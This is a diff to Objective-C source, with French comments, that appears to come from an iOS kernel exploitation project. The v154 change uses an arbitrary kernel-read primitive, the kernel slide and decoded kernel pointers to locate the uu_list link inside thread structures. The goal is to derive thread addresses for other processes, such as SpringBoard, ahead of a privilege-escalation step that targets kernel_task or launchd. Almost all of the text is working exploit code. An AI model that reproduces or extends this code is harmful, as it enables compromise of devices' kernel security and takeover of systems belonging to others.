@@ -1660,25 +1660,23 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v153: B1b -- MESURE PURE: l'offset du uthread dans le thread.
+    // v154: B1b -- MESURE PURE: le maillon uu_list, par invariant.
     //
-    // Mesure v151 (runlog_v151a), sur NOTRE proc :
-    //   proc + 0x90 = 0xffffffde1e406e60  (next de la liste des uthread)
-    //   proc + 0x98 = 0xffffffde1d38ff18  (prev)
-    //   -> la liste a plusieurs elements, et notre thread (0xffffffde1cf0a890)
-    //      n'en est PAS le premier : aucun maillon dans [thread+0x300,
-    //      thread+0x900] n'apparait dans proc+0x00..0x100.
+    // Mesure v153 (runlog_v153a) : aucun mot de [thread+0x500, thread+0x6c0]
+    // ne vaut la tete de la liste des uthread (proc+0x90).  C'est attendu :
+    // notre thread n'est ni le premier ni le dernier de la liste, donc son
+    // maillon pointe vers d'autres uthread, pas vers la tete.
     //
-    // Pour relier un maillon de uthread a la base de son thread, il faut
-    // l'offset du champ uu_list DANS le uthread, plus l'offset du uthread dans
-    // le thread.  Les deux se mesurent d'un coup : le maillon uu_list d'un
-    // uthread a un de ses deux pointeurs egal a la tete de la liste, donc
-    //   proc + 0x90  se retrouve DANS le thread, a l'adresse du maillon.
-    // On scanne [thread+0x500, thread+0x900] et on signale toute valeur egale a
-    // proc + 0x90 ou proc + 0x98.  L'offset trouve est le delta
-    //   delta = adresse_du_maillon - base_du_thread
-    // et alors, pour SpringBoard :
-    //   thread = *(proc + 0x90) - delta
+    // Le maillon se reconnait alors par son INVARIANT, comme une tete de liste :
+    // pour un maillon a l'adresse A dont le next vaut N, *(N + 8) == A.
+    // Le uthread est embarque dans le thread a partir de 0x5e8 (thread_size de
+    // la table) et l'element de zone fait 0x7e8 : on scanne [0x5e8, 0x8e8].
+    //
+    // L'offset trouve donne delta = adresse_du_maillon - base_du_thread, et
+    // alors, pour n'importe quel proc :
+    //     thread = *(proc + 0x90) - delta
+    //
+    // KRW_UTHREAD_CHUNK=0..2 (0x100 octets par tranche, 16 lectures).
     //
     // Aucune ecriture noyau.  Chaque adresse est verifiee canonique avant
     // lecture.
@@ -1696,13 +1694,13 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     const uint64_t kSign39 = 0x4000000000ULL;
     const uint64_t kProcUthreadList = 0x90;   // MESURE v151 : tete de la liste
 
-    // v153 : hisse AVANT le premier goto.  Une declaration __strong (ARC) ne
+    // v154 : hisse AVANT le premier goto.  Une declaration __strong (ARC) ne
     // peut pas etre sautee par un goto -- c'est l'erreur de build de v144.
     NSString *chunkEnv = [NSProcessInfo.processInfo.environment
-        objectForKey:@"KRW_THREAD_CHUNK"];
+        objectForKey:@"KRW_UTHREAD_CHUNK"];
     long chunk = chunkEnv.length ? strtol(chunkEnv.UTF8String, NULL, 0) : 0;
     if (chunk < 0) chunk = 0;
-    if (chunk > 1) chunk = 1;
+    if (chunk > 2) chunk = 2;
 
     uint64_t (^dec39)(uint64_t) = ^uint64_t(uint64_t raw) {
         uint64_t v = raw & kVA39;
@@ -1735,7 +1733,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v153 slide=%#llx selfpid=%d thread_name=%u chunk=%ld",
+            @"B1b_SYNC v154 slide=%#llx selfpid=%d thread_name=%u chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, chunk]];
 
         // ===== S1: notre tache -> notre espace IPC -> notre port de thread =====
@@ -1811,13 +1809,17 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S2: ou est le maillon uu_list dans notre thread ? =====
+        // ===== S2: le maillon uu_list, par invariant =====
         {
-            uint64_t base = thread + 0x500 + (uint64_t)chunk * 0x200;
+            uint64_t chunkOff = 0x5e8 + (uint64_t)chunk * 0x100;
+            uint64_t base = thread + chunkOff;
             [self writeRunLog:[NSString stringWithFormat:
                 @"S2_SCAN chunk=%ld base=%#llx (thread+%#llx) ops=%d",
-                chunk, base, (uint64_t)(0x500 + chunk * 0x200), b1bOps]];
-            for (int r = 0; r < 25 && b1bOps < B1B_BUDGET - 2; r++) {
+                chunk, base, chunkOff, b1bOps]];
+            uint64_t words[32];
+            uint64_t wordAddr[32];
+            int nWord = 0;
+            for (int r = 0; r < 16 && b1bOps < B1B_BUDGET - 16; r++) {
                 uint64_t addr = base + (uint64_t)r * 16;
                 if (!safe(addr)) continue;
                 uint64_t pair[2] = {0, 0};
@@ -1826,27 +1828,58 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     continue;
                 }
                 b1bOps++;
-                for (int k = 0; k < 2; k++) {
-                    uint64_t v = pair[k];
-                    uint64_t d = dec39(v);
-                    uint64_t off = (uint64_t)(0x500 + chunk * 0x200) +
-                                   (uint64_t)r * 16 + (uint64_t)k * 8;
-                    BOOL isHead = (d == listHead) || (v == listHead);
-                    BOOL isHeadPrev = (d == listHead + 8) || (v == listHead + 8);
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S2_W thread+%#04llx raw=%#llx dec=%#llx canon=%d "
-                        @"isHead=%d isHeadPrev=%d",
-                        (unsigned long long)off, v, d, safe(d) ? 1 : 0,
-                        isHead ? 1 : 0, isHeadPrev ? 1 : 0]];
-                    if (isHead || isHeadPrev) {
-                        [self writeRunLog:[NSString stringWithFormat:
-                            @"S2_FOUND delta=%#llx (maillon uu_list a thread+%#llx) "
-                            @"raw=%#llx dec=%#llx",
-                            (unsigned long long)off,
-                            (unsigned long long)off, v, d]];
-                    }
+                for (int k = 0; k < 2 && nWord < 32; k++) {
+                    words[nWord] = pair[k];
+                    wordAddr[nWord] = addr + (uint64_t)k * 8;
+                    nWord++;
                 }
             }
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S2_SCAN nWord=%d ops=%d couvre thread+%#llx..+%#llx",
+                nWord, b1bOps,
+                (unsigned long long)(nWord ? wordAddr[0] - thread : 0),
+                (unsigned long long)(nWord ? wordAddr[nWord - 1] - thread + 8 : 0)]];
+            for (int i = 0; i < nWord; i++) {
+                uint64_t v = words[i];
+                uint64_t d = dec39(v);
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S2_W thread+%#04llx raw=%#llx dec=%#llx canon=%d isHead=%d",
+                    (unsigned long long)(wordAddr[i] - thread), v, d,
+                    safe(d) ? 1 : 0, (d == listHead) ? 1 : 0]];
+            }
+
+            // invariant de maillon : pour un maillon a A, *(next + 8) == A
+            int nCand = 0, nFound = 0;
+            for (int i = 0; i + 1 < nWord && b1bOps < B1B_BUDGET - 2; i++) {
+                uint64_t nx = dec39(words[i]);
+                uint64_t pv = dec39(words[i + 1]);
+                if (!safe(nx) || !safe(pv)) continue;
+                if (nx == pv) continue;
+                nCand++;
+                uint64_t back = 0;
+                int st = 0;
+                if (safe(nx + 8)) {
+                    st = krw_kreadbuf(nx + 8, &back, sizeof(back));
+                    b1bOps++;
+                }
+                BOOL ok = (st == KRWStatusOK && dec39(back) == wordAddr[i]);
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S2_INV i=%d thread+%#04llx next=%#llx prev=%#llx back=%#llx "
+                    @"inv=%d ops=%d",
+                    i, (unsigned long long)(wordAddr[i] - thread), nx, pv,
+                    dec39(back), ok ? 1 : 0, b1bOps]];
+                if (ok) {
+                    nFound++;
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S2_FOUND delta=%#llx (maillon a thread+%#llx) next=%#llx "
+                        @"prev=%#llx",
+                        (unsigned long long)(wordAddr[i] - thread),
+                        (unsigned long long)(wordAddr[i] - thread), nx, pv]];
+                }
+            }
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S2_RESULT chunk=%ld nWord=%d nCand=%d nFound=%d ops=%d budget=%d",
+                chunk, nWord, nCand, nFound, b1bOps, B1B_BUDGET]];
         }
 
     b1b_done:;
@@ -1854,7 +1887,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v153: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v154: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
